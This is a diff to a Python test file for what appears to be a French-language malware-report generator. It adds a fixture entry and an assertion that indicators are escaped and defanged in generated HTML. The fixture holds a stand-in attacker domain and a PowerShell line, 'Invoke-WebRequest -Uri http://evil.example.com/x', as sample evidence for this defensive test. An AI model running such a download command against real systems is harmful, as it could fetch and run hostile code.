@@ -52,6 +52,8 @@ def _rapport(tid: str, evidence: str) -> dict:
             "attack": [{"id": "T1053.005", "name": "Scheduled Task", "source": "rule", "confidence": "high", "evidence": evidence}],
             "iocs": [{"type": "domain", "value": "evil.example.com", "source": "extraction"},
                      {"type": "url", "value": "http://evil.example.com/x", "source": "extraction"}],
+            "sensitive_apis": [{"name": "Invoke-WebRequest", "category": "reseau", "source": "static_string",
+                                "evidence": f"code : Invoke-WebRequest -Uri http://evil.example.com/x {PIEGE}"}],
             "rejected_claims": [PIEGE]}
 
 
@@ -112,6 +114,7 @@ def test_generer_echappe_et_neutralise(depot):
     cas = (depot / "site/cas/dev-regles/T01.html").read_text(encoding="utf-8")
     assert "evil[.]example[.]com" in cas and "hxxp://" in cas
     assert "Content-Security-Policy" in cas
+    assert 'id="apis"' in cas and "<code>Invoke-WebRequest</code>" in cas and "static_string" in cas
 
 
 def test_dataset_ne_lit_jamais_la_validation(tmp_path, monkeypatch):
